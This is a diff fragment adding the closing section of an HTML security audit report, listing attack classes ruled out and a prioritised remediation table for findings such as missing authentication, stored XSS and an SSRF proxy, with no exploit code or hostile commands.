+      <li>Prototype pollution: SQLite strips prototype chains — no server-side effect</li>
+      <li>Race conditions: SQLite serialises writes — double state-transition not achievable</li>
+      <li>ReDoS on search: uses <code>String.includes()</code> not <code>RegExp(q)</code> — safe</li>
+    </ul>
+  </div>
+
+  <!-- ═══ REMEDIATION PRIORITY ═══ -->
+  <h2>Remediation Priority Order</h2>
+  <table>
+    <thead><tr><th>#</th><th>Finding</th><th>Severity</th><th>Effort</th><th>Unlocks</th></tr></thead>
+    <tbody>
+      <tr><td>1</td><td>CRIT-1 — Implement authentication middleware</td><td class="fail">Critical</td><td>High</td><td>Resolves CRIT-1, HIGH-3, HIGH-4; enables CC6.1/CC6.2/CC6.3/V2/V3/V4</td></tr>
+      <tr><td>2</td><td>CRIT-2 — Server-side state machine enforcement</td><td class="fail">Critical</td><td>Medium</td><td>Closes state machine bypass chain</td></tr>
+      <tr><td>3</td><td>CRIT-3 — URL validation on actions_url</td><td class="fail">Critical</td><td>Low</td><td>Eliminates stored XSS vector</td></tr>
+      <tr><td>4</td><td>HIGH-3 — Add structured audit event emission</td><td class="partial">High</td><td>Medium</td><td>Closes CC7.1, ASVS V7.1.2</td></tr>
+      <tr><td>5</td><td>MED-3 — Install helmet + CORS</td><td style="color:var(--yellow)">Medium</td><td>Low</td><td>Closes ASVS V14.4.1, V14.5.3; also mitigates CRIT-3</td></tr>
+      <tr><td>6</td><td>HIGH-2 — Enforce pagination server-side</td><td class="partial">High</td><td>Low</td><td>Closes CC6.3, ASVS V4.2.1</td></tr>
+      <tr><td>7</td><td>HIGH-4 — Add rate limiting</td><td class="partial">High</td><td>Low</td><td>Closes ASVS V4.3.1</td></tr>
+      <tr><td>8</td><td>HIGH-1 — Soft-delete cascade cleanup</td><td class="partial">High</td><td>Medium</td><td>Closes permanent DoS vector</td></tr>
+      <tr><td>9</td><td>MED-2 — Restrict SSRF proxy</td><td style="color:var(--yellow)">Medium</td><td>Low</td><td>Eliminates SSRF surface</td></tr>
+      <tr><td>10</td><td>MED-1 — Restrict /metrics endpoint</td><td style="color:var(--yellow)">Medium</td><td>Low</td><td>Closes information disclosure</td></tr>
+      <tr><td>11</td><td>MED-4 — Sanitize error messages</td><td style="color:var(--yellow)">Medium</td><td>Low</td><td>Closes CWE-209</td></tr>
+      <tr><td>12</td><td>MED-5 — Add hard delete / purge</td><td style="color:var(--yellow)">Medium</td><td>Medium</td><td>Closes ASVS V8.3.4</td></tr>
+      <tr><td>13-17</td><td>MED-6, MED-7, LOW-1–3 — Remaining medium/low</td><td>Low–Medium</td><td>Low</td><td>Defense-in-depth</td></tr>
+    </tbody>
+  </table>
+
+</div><!-- /container -->
+
+<footer>
+  TheGuardians Security Report &nbsp;|&nbsp; Run: run-20261214-190258 &nbsp;|&nbsp;
+  Generated: 2026-12-14 &nbsp;|&nbsp;
+  Specialists: static-analyzer · compliance-auditor · pen-tester · red-teamer
+</footer>
+
+</body>
+</html>
